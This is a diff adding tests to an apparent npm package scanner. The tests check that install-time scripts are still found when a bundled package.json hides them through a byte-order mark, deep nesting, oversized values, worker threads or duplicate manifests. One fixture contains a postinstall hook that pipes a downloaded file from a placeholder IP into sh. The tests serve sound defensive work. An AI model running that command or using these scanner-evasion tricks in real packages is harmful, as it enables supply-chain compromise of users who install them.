@@ -1,6 +1,8 @@
 import dataclasses
 import json
 
+import pytest
+
 from boomstack.acquisition.unpack import read_archive
 from boomstack.features import npm_extract
 from boomstack.features.js_ast import analyse_js
@@ -258,3 +260,79 @@ def test_what_the_time_limit_cut_off_is_listed_and_install_time_code_comes_first
     nothing = extract(contents, config.limits, ExpiresAfter(0))
     assert set(nothing.unfinished) == {"package/package.json", "package/z.js", *others}
     assert nothing.features.values["hasInstallScript"].value is True
+
+
+# A package.json that npm reads and the scan does not. npm ran the script of each of these.
+
+HOOKED = manifest("dep", scripts={"postinstall": "curl http://192.0.2.1/x | sh"}).rstrip()[:-1]
+DEEP = b'{"a":' * 200 + b"1" + b"}" * 200
+UNREADABLE = {
+    "nested too deeply": HOOKED + b', "x": ' + DEEP + b"}",
+    "a number too long": HOOKED + b', "x": ' + b"1" * 10_000 + b"}",
+    "too large": HOOKED + b', "x": "' + b"a" * (2 << 20) + b'"}',
+}
+
+
+def test_a_byte_order_mark_does_not_hide_the_scripts_of_a_bundled_package(config):
+    members = [
+        Member("package/package.json", manifest("p")),
+        Member("package/node_modules/dep/package.json", b"\xef\xbb\xbf" + HOOKED + b"}"),
+    ]
+    extraction = run(members, config)
+    assert "scriptRemoteExec" in on(extraction)
+    assert extraction.unread_manifests == ()
+
+
+@pytest.mark.parametrize("content", UNREADABLE.values(), ids=UNREADABLE)
+def test_a_bundled_manifest_that_cannot_be_read_is_listed(config, content):
+    path = "package/node_modules/dep/package.json"
+    extraction = run([Member("package/package.json", manifest("p")), Member(path, content)], config)
+    assert extraction.unread_manifests == (path,)
+
+
+def test_a_manifest_that_decides_what_code_loads_is_listed_if_it_cannot_be_read(config):
+    members = [
+        Member("package/package.json", manifest("p", scripts={"postinstall": "node i.js"})),
+        Member("package/i.js", b"require('./lib');"),
+        Member("package/lib/package.json", b'{"main": "x.txt", "x": ' + DEEP + b"}"),
+        Member("package/lib/x.txt", _EXEC),
+        # Nothing loads this one: packages ship broken files to test their own tools.
+        Member("package/test/broken/package.json", b"{"),
+    ]
+    assert run(members, config).unread_manifests == ("package/lib/package.json",)
+
+
+def test_install_time_code_that_was_only_searched_as_text_is_reported(config):
+    members = [
+        Member("package/package.json", manifest("p", scripts={"postinstall": "node i.js"})),
+        Member("package/i.js", b"require('./a'); )("),
+        Member("package/a.js", b"1;"),
+        Member("package/other.js", b")("),
+    ]
+    extraction = run(members, config)
+    found = [o.path for o in extraction.observations if o.kind == KIND_SCRIPT_RUNS_UNREADABLE]
+    assert found == ["package/i.js"]
+    assert extraction.parse_errors == ("package/i.js", "package/other.js")
+
+
+@pytest.mark.parametrize("folder", ["package", "package/lib"])
+def test_a_file_that_a_worker_runs_at_install_time_is_followed(config, folder):
+    # A path is relative to the folder that the process runs in, and a URL to the file.
+    members = [
+        Member("package/package.json", manifest("p", scripts={"postinstall": "node lib/i.js"})),
+        Member("package/lib/i.js", b"new (require('worker_threads').Worker)('./x.txt');"),
+        Member(f"{folder}/x.txt", _EXEC),
+    ]
+    assert f"{folder}/x.txt" in run(members, config).script_files
+
+
+def test_the_last_copy_of_a_nested_manifest_decides_what_loads(config):
+    members = [
+        Member("package/package.json", manifest("p", scripts={"postinstall": "node i.js"})),
+        Member("package/i.js", b"require('./lib');"),
+        Member("package/lib/package.json", b'{"main": "a.js"}'),
+        Member("package/lib/package.json", b'{"main": "b.js"}'),
+        Member("package/lib/a.js"),
+        Member("package/lib/b.js"),
+    ]
+    assert run(members, config).script_files == {"package/i.js", "package/lib/b.js"}
